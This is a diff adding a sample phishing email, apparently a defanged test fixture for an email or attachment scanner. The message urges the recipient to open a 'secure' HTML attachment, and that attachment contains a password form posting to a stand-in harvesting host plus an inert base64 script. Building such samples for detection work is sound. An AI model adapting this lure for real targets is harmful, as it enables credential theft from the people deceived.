@@ -1,0 +1,31 @@
+Return-Path: <portal@html-lure.invalid>
+Received: from smtp.html-lure.invalid ([198.51.100.140]) by
+ mx.northwind.example with ESMTP id atth1; Tue, 15 Jan 2024 15:30:00 +0000
+From: Document Portal <portal@html-lure.invalid>
+To: employee@northwind.example
+Subject: Secure Encrypted Message Attached (HTML Lure)
+Date: Mon, 15 Jan 2024 15:30:00 +0000
+Message-ID: <att-html-008@html-lure.invalid>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="===============9900112233445566778=="
+
+--===============9900112233445566778==
+Content-Type: text/plain; charset="utf-8"
+
+Open the attached encrypted HTML document to view your message.
+
+--===============9900112233445566778==
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: 7bit
+Content-Disposition: attachment; filename="secure_message.html"
+MIME-Version: 1.0
+
+<!DOCTYPE html>
+<html><body>
+<form action="https://harvest-creds.invalid/submit" method="post">
+  <input type="password" name="pw" />
+</form>
+<script>var decoded = atob("aW5lcnQ=");</script>
+</body></html>
+
+--===============9900112233445566778==--
